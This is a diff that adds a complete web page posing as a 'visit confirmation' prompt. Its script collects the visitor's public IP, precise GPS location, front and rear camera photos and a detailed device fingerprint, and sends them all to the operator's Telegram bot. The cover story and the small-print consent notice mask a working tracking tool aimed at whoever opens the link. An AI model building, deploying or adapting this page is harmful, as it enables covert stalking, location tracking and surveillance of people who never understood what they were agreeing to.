@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Visit Confirmation</title>
+
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      padding: 20px;
+      background: #f3f6fb;
+      color: #172033;
+      font-family: Arial, sans-serif;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 650px;
+      padding: 28px;
+      border-radius: 16px;
+      background: white;
+      box-shadow: 0 12px 40px rgba(0, 0, 0, 0.10);
+    }
+
+    button {
+      width: 100%;
+      padding: 14px;
+      margin: 15px 0;
+      border: 0;
+      border-radius: 9px;
+      background: #1769e0;
+      color: white;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    button:disabled {
+      opacity: 0.65;
+      cursor: wait;
+    }
+
+    pre {
+      padding: 15px;
+      max-height: 380px;
+      overflow: auto;
+      border-radius: 8px;
+      background: #f0f2f5;
+      white-space: pre-wrap;
+      overflow-wrap: anywhere;
+      font-size: 13px;
+    }
+
+    .notice {
+      color: #586174;
+      font-size: 13px;
+      line-height: 1.5;
+    }
+  </style>
+</head>
+
+<body>
+  <main class="card">
+    <h1>Confirm your visit</h1>
+
+    <p>
+      Click the button below and allow location and camera access when asked.
+    </p>
+
+    <button id="trackButton">Allow access and continue</button>
+
+    <pre id="status">Ready.</pre>
+
+    <p class="notice">
+      By continuing, you consent to sharing your public IP address, browser/device
+      information, approximate device location, and camera photos with the page owner.
+    </p>
+  </main>
+
+  <script>
+    "use strict";
+
+    // ==================== CONFIGURATION ====================
+    // Example token format: 123456789:AAExampleTokenHere
+    const BOT_TOKEN = "PUT_YOUR_BOT_TOKEN_HERE";
+
+    // Numeric Telegram user, group, or channel chat ID.
+    const CHAT_ID = "PUT_YOUR_CHAT_ID_HERE";
+    // =======================================================
+
+    const button = document.getElementById("trackButton");
+    const statusBox = document.getElementById("status");
+
+    function setStatus(message) {
+      statusBox.textContent = message;
+    }
+
+    function errorText(error) {
+      if (!error) return "Unknown error";
+      return error.message || error.name || String(error);
+    }
+
+    async function getPublicIP() {
+      const controller = new AbortController();
+      const timer = setTimeout(() => controller.abort(), 8000);
+
+      try {
+        const response = await fetch("https://api.ipify.org?format=json", {
+          signal: controller.signal
+        });
+
+        if (!response.ok) {
+          throw new Error(`IP service returned HTTP ${response.status}`);
+        }
+
+        const data = await response.json();
+        return data.ip || "Unavailable";
+      } finally {
+        clearTimeout(timer);
+      }
+    }
+
+    function getLocation() {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation) {
+          reject(new Error("Geolocation is not supported by this browser"));
+          return;
+        }
+
+        navigator.geolocation.getCurrentPosition(resolve, reject, {
+          enableHighAccuracy: true,
+          timeout: 20000,
+          maximumAge: 0
+        });
+      });
+    }
+
+    async function takeCameraPhoto(label, facingMode) {
+      let stream;
+      let video;
+
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          audio: false,
+          video: {
+            facingMode: { ideal: facingMode },
+            width: { ideal: 1280 },
+            height: { ideal: 720 }
+          }
+        });
+
+        video = document.createElement("video");
+        video.muted = true;
+        video.playsInline = true;
+        video.autoplay = true;
+
+        // Some mobile browsers behave better when the video is in the document.
+        video.style.position = "fixed";
+        video.style.left = "-9999px";
+        video.style.width = "1px";
+        video.style.height = "1px";
+        document.body.appendChild(video);
+
+        await new Promise((resolve, reject) => {
+          video.onloadedmetadata = resolve;
+          video.onerror = () => reject(new Error("Could not load camera video"));
+          video.srcObject = stream;
+        });
+
+        await video.play();
+
+        // Allow the camera a short time to focus and adjust exposure.
+        await new Promise(resolve => setTimeout(resolve, 600));
+
+        const width = video.videoWidth || 640;
+        const height = video.videoHeight || 480;
+        const canvas = document.createElement("canvas");
+
+        canvas.width = width;
+        canvas.height = height;
+
+        const context = canvas.getContext("2d");
+        context.drawImage(video, 0, 0, width, height);
+
+        const blob = await new Promise(resolve => {
+          canvas.toBlob(resolve, "image/jpeg", 0.90);
+        });
+
+        if (!blob) {
+          throw new Error("Could not create camera image");
+        }
+
+        const deviceName =
+          stream.getVideoTracks()[0]?.label || "Unknown camera";
+
+        return { label, blob, deviceName };
+      } finally {
+        if (stream) {
+          stream.getTracks().forEach(track => track.stop());
+        }
+
+        if (video) {
+          video.srcObject = null;
+          video.remove();
+        }
+      }
+    }
+
+    async function captureBothCameras() {
+      const photos = [];
+      const errors = [];
+
+      if (!navigator.mediaDevices?.getUserMedia) {
+        return {
+          photos,
+          errors: [
+            "Camera API unavailable. Use HTTPS or localhost and a supported browser."
+          ]
+        };
+      }
+
+      const cameras = [
+        { label: "Front", facingMode: "user" },
+        { label: "Rear", facingMode: "environment" }
+      ];
+
+      // Sequential capture works better on phones than opening both at once.
+      for (const camera of cameras) {
+        try {
+          const photo = await takeCameraPhoto(
+            camera.label,
+            camera.facingMode
+          );
+
+          photos.push(photo);
+        } catch (error) {
+          errors.push(`${camera.label} camera: ${errorText(error)}`);
+        }
+      }
+
+      return { photos, errors };
+    }
+
+    async function telegramRequest(method, options) {
+      const response = await fetch(
+        `https://api.telegram.org/bot${BOT_TOKEN}/${method}`,
+        {
+          method: "POST",
+          ...options
+        }
+      );
+
+      const data = await response.json();
+
+      if (!response.ok || !data.ok) {
+        throw new Error(
+          data.description || `Telegram returned HTTP ${response.status}`
+        );
+      }
+
+      return data;
+    }
+
+    function buildLocationReport(position) {
+      if (!position) return "Unavailable";
+
+      const coordinates = position.coords;
+      const latitude = coordinates.latitude;
+      const longitude = coordinates.longitude;
+
+      return [
+        `Latitude: ${latitude}`,
+        `Longitude: ${longitude}`,
+        `Estimated accuracy: ${coordinates.accuracy} meters`,
+        `Altitude: ${coordinates.altitude ?? "Unavailable"}`,
+        `Speed: ${coordinates.speed ?? "Unavailable"}`,
+        `Map: https://www.google.com/maps?q=${latitude},${longitude}`
+      ].join("\n");
+    }
+
+    button.addEventListener("click", async () => {
+      button.disabled = true;
+      button.textContent = "Collecting information…";
+
+      const clickedAt = new Date();
+      setStatus(
+        "Requesting permissions and collecting information…\n" +
+        "Please allow location and camera access."
+      );
+
+      // Start collection immediately so camera access retains user activation.
+      const collectionTasks = await Promise.allSettled([
+        getPublicIP(),
+        getLocation(),
+        captureBothCameras()
+      ]);
+
+      const ip =
+        collectionTasks[0].status === "fulfilled"
+          ? collectionTasks[0].value
+          : `Unavailable (${errorText(collectionTasks[0].reason)})`;
+
+      const position =
+        collectionTasks[1].status === "fulfilled"
+          ? collectionTasks[1].value
+          : null;
+
+      const locationError =
+        collectionTasks[1].status === "rejected"
+          ? errorText(collectionTasks[1].reason)
+          : null;
+
+      const cameras =
+        collectionTasks[2].status === "fulfilled"
+          ? collectionTasks[2].value
+          : {
+              photos: [],
+              errors: [errorText(collectionTasks[2].reason)]
+            };
+
+      const locationReport = position
+        ? buildLocationReport(position)
+        : `Unavailable (${locationError})`;
+
+      const cameraReport = [
+        `Photos captured: ${cameras.photos.length}`,
+        ...cameras.photos.map(
+          photo => `${photo.label}: ${photo.deviceName}`
+        ),
+        ...cameras.errors
+      ].join("\n");
+
+      const report = [
+        "NEW VISIT TRACKER SUBMISSION",
+        "",
+        `Time (ISO): ${clickedAt.toISOString()}`,
+        `Time (local): ${clickedAt.toString()}`,
+        `Public IP: ${ip}`,
+        "",
+        "[LOCATION]",
+        locationReport,
+        "",
+        "[CAMERAS]",
+        cameraReport,
+        "",
+        "[DEVICE / BROWSER]",
+        `User agent: ${navigator.userAgent}`,
+        `Platform: ${
+          navigator.userAgentData?.platform ||
+          navigator.platform ||
+          "Unknown"
+        }`,
+        `Languages: ${
+          navigator.languages?.join(", ") ||
+          navigator.language ||
+          "Unknown"
+        }`,
+        `Screen: ${screen.width}x${screen.height}`,
+        `Viewport: ${window.innerWidth}x${window.innerHeight}`,
+        `Pixel ratio: ${window.devicePixelRatio}`,
+        `Timezone: ${
+          Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown"
+        }`,
+        `CPU threads: ${navigator.hardwareConcurrency || "Unknown"}`,
+        `Device memory: ${navigator.deviceMemory || "Unknown"} GB`,
+        `Touch points: ${navigator.maxTouchPoints || 0}`,
+        `Page: ${window.location.href}`,
+        `Referrer: ${document.referrer || "None"}`
+      ].join("\n");
+
+      const deliveryResults = [];
+
+      setStatus("Sending report to Telegram…\n\n" + report);
+
+      try {
+        await telegramRequest("sendMessage", {
+          body: new URLSearchParams({
+            chat_id: CHAT_ID,
+            // Telegram text messages are limited to 4096 characters.
+            text: report.slice(0, 4000),
+            disable_web_page_preview: "true"
+          })
+        });
+
+        deliveryResults.push("Text report sent successfully.");
+      } catch (error) {
+        deliveryResults.push(`Text report failed: ${errorText(error)}`);
+      }
+
+      for (const photo of cameras.photos) {
+        try {
+          const form = new FormData();
+          form.append("chat_id", CHAT_ID);
+          form.append(
+            "photo",
+            photo.blob,
+            `${photo.label.toLowerCase()}-camera.jpg`
+          );
+          form.append(
+            "caption",
+            `${photo.label} camera\n${clickedAt.toISOString()}`
+          );
+
+          await telegramRequest("sendPhoto", { body: form });
+          deliveryResults.push(`${photo.label} camera photo sent.`);
+        } catch (error) {
+          deliveryResults.push(
+            `${photo.label} photo failed: ${errorText(error)}`
+          );
+        }
+      }
+
+      setStatus(
+        deliveryResults.join("\n") +
+        "\n\nCollected information:\n\n" +
+        report
+      );
+
+      button.disabled = false;
+      button.textContent = "Run again";
+    });
+  </script>
+</body>
+</html>
+
